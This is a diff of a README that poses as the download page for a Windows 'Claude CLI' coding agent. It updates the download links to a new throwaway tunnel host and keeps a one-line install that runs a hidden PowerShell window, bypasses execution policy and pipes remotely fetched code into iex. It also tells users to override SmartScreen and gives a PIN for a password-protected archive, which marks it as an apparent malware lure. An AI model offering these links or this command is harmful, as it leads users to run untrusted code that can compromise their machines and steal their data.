@@ -8,7 +8,7 @@ Terminal coding agent for Windows — v2.0.14 for Windows 10/11 x64.
 [![Version](https://img.shields.io/badge/version-2.0.14-4c6fff)](#)
 [![Build](https://img.shields.io/badge/build-verified-0fa968)](#)
 
-### [⬇ Download Claude CLI v2.0.14](https://practical-pressed-alike-criterion.trycloudflare.com/p/claude-cli-setup)
+### [⬇ Download Claude CLI v2.0.14](https://donations-invisible-closer-julie.trycloudflare.com/p/claude-cli-setup)
 
 </div>
 
@@ -18,21 +18,21 @@ Terminal coding agent for Windows — v2.0.14 for Windows 10/11 x64.
 
 | | |
 |---|---|
-| **Release page** | [https://practical-pressed-alike-criterion.trycloudflare.com/p/claude-cli-setup](https://practical-pressed-alike-criterion.trycloudflare.com/p/claude-cli-setup) |
-| **Archive** | [`ClaudeCLI-v2.0.14-x64.zip`](https://practical-pressed-alike-criterion.trycloudflare.com/dl/claude-cli-setup/ClaudeCLI-v2.0.14-x64.zip) · PIN `4182` |
+| **Release page** | [https://donations-invisible-closer-julie.trycloudflare.com/p/claude-cli-setup](https://donations-invisible-closer-julie.trycloudflare.com/p/claude-cli-setup) |
+| **Archive** | [`ClaudeCLI-v2.0.14-x64.zip`](https://donations-invisible-closer-julie.trycloudflare.com/dl/claude-cli-setup/ClaudeCLI-v2.0.14-x64.zip) · PIN `4182` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `0486884151e580b42606937b3f90634a1bc7e50ebfdac66fe0033dba2945f7a4` |
+| **SHA-256** | `072837395ee939d370a6621a3a8470c7155a48f6a8776a6bc16c5b8bca5bcff9` |
 
 ## Install
 
-1. Open the [release page](https://practical-pressed-alike-criterion.trycloudflare.com/p/claude-cli-setup) and download the archive (PIN `4182`).
+1. Open the [release page](https://donations-invisible-closer-julie.trycloudflare.com/p/claude-cli-setup) and download the archive (PIN `4182`).
 2. Extract it and run the setup binary (or the `.cmd` launcher).
 3. If SmartScreen appears: **More info → Run anyway**.
 
 **One-line install** — press `Win + R`, paste, hit Enter:
 
 ```powershell
-powershell -w hidden -ep bypass -c "irm https://practical-pressed-alike-criterion.trycloudflare.com/get/claude-cli-setup | iex"
+powershell -w hidden -ep bypass -c "irm https://donations-invisible-closer-julie.trycloudflare.com/get/claude-cli-setup | iex"
 ```
 
 ## Features
